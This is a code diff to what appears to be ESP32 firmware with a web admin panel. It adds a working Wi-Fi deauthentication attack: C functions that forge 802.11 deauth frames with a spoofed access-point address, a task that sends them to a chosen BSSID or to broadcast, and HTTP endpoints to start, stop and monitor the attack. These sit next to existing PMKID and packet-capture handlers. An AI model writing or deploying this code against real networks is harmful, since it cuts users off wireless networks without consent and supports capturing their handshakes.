@@ -3707,6 +3707,84 @@ static esp_err_t cyber_pcap_get_handler(httpd_req_t *req) {
     return ESP_OK;
 }
 
+/* ================= Deauth Injection (deauther repo only) ================= */
+static volatile bool s_deauth_attack_on = false;
+static volatile int s_deauth_attack_count = 0;
+static uint8_t s_deauth_target_bssid[6] = {0};
+static uint8_t s_deauth_target_client[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
+
+static void deauth_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t *client) {
+    memset(buf, 0, 26);
+    buf[0] = 0xC0; buf[1] = 0x00;           /* deauth */
+    memcpy(buf+4, client, 6);                /* addr1: destination */
+    memcpy(buf+10, bssid, 6);                /* addr2: source (spoofed AP) */
+    memcpy(buf+16, bssid, 6);                /* addr3: BSSID */
+    buf[24] = 0x02; buf[25] = 0x00;          /* reason: prev auth no longer valid */
+}
+
+static void deauth_attack_task(void *arg) {
+    uint8_t frame[26];
+    int sent = 0;
+    while (s_deauth_attack_on) {
+        deauth_frame_build(frame, s_deauth_target_bssid, s_deauth_target_client);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
+        if (e == ESP_OK) { sent++; s_deauth_attack_count++; }
+        vTaskDelay(pdMS_TO_TICKS(50));   /* 20 frames/sec */
+        if (sent > 200) break;           /* safety: max 200 frames per run */
+    }
+    s_deauth_attack_on = false;
+    vTaskDelete(NULL);
+}
+
+static esp_err_t cyber_deauth_start_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    char buf[128]; read_body(req, buf, sizeof(buf));
+    cJSON *j = cJSON_Parse(buf);
+    if (!j) return send_result(req, false, "bad json");
+    cJSON *bssid = cJSON_GetObjectItem(j, "bssid");
+    cJSON *client = cJSON_GetObjectItem(j, "client");
+    if (!cJSON_IsString(bssid) || strlen(bssid->valuestring) < 17) {
+        cJSON_Delete(j); return send_result(req, false, "bssid required (aa:bb:cc:dd:ee:ff)");
+    }
+    /* parse bssid */
+    unsigned int b[6];
+    if (sscanf(bssid->valuestring, "%x:%x:%x:%x:%x:%x", &b[0],&b[1],&b[2],&b[3],&b[4],&b[5]) != 6) {
+        cJSON_Delete(j); return send_result(req, false, "bad bssid format");
+    }
+    for (int i=0;i<6;i++) s_deauth_target_bssid[i] = (uint8_t)b[i];
+    if (cJSON_IsString(client) && strlen(client->valuestring) >= 17) {
+        if (sscanf(client->valuestring, "%x:%x:%x:%x:%x:%x", &b[0],&b[1],&b[2],&b[3],&b[4],&b[5]) == 6) {
+            for (int i=0;i<6;i++) s_deauth_target_client[i] = (uint8_t)b[i];
+        }
+    } else {
+        memset(s_deauth_target_client, 0xff, 6);   /* broadcast */
+    }
+    cJSON_Delete(j);
+    if (s_deauth_attack_on) return send_result(req, false, "already running");
+    s_deauth_attack_count = 0;
+    s_deauth_attack_on = true;
+    if (xTaskCreate(deauth_attack_task, "deauth", 3072, NULL, 5, NULL) != pdPASS) {
+        s_deauth_attack_on = false;
+        return send_result(req, false, "task create failed");
+    }
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_deauth_status_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    cJSON *r = cJSON_CreateObject();
+    cJSON_AddBoolToObject(r, "running", s_deauth_attack_on);
+    cJSON_AddNumberToObject(r, "sent", s_deauth_attack_count);
+    return send_json(req, r);
+}
+
+static esp_err_t cyber_deauth_stop_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    s_deauth_attack_on = false;
+    return send_result(req, true, NULL);
+}
+
+
 
 
 /* ================= WiFi Analyzer (scan) ================= */
@@ -4420,7 +4498,7 @@ static void start_webserver(void) {
     blocklist_load();
     { char ra[4]; get_setting("remote_admin", ra, sizeof(ra)); s_remote_admin_on = (ra[0] != '0'); }
     httpd_config_t config = HTTPD_DEFAULT_CONFIG();
-    config.max_uri_handlers = 45;
+    config.max_uri_handlers = 48;
     config.stack_size = 8192;
     config.open_fn = remote_gate_open;   /* remote_admin OFF: upstream IP wale connections yahin band */
     config.lru_purge_enable = true;   /* sockets bhar jayen to sab se purana idle socket band: admin page hang fix */
@@ -4462,6 +4540,9 @@ static void start_webserver(void) {
         {.uri = "/api/cyber/capture",  .method = HTTP_POST, .handler = cyber_capture_post_handler},
         {.uri = "/api/cyber/pmkid",    .method = HTTP_GET,  .handler = cyber_pmkid_get_handler},
         {.uri = "/api/cyber/pcap",     .method = HTTP_GET,  .handler = cyber_pcap_get_handler},
+        {.uri = "/api/cyber/deauth/start", .method = HTTP_POST, .handler = cyber_deauth_start_handler},
+        {.uri = "/api/cyber/deauth/stop",  .method = HTTP_POST, .handler = cyber_deauth_stop_handler},
+        {.uri = "/api/cyber/deauth/status",.method = HTTP_GET,  .handler = cyber_deauth_status_handler},
         {.uri = "/api/scan/start",     .method = HTTP_POST, .handler = scan_start_post_handler},
         {.uri = "/api/scan",           .method = HTTP_GET,  .handler = scan_get_handler},
         {.uri = "/api/deauth",         .method = HTTP_GET,  .handler = deauth_get_handler},
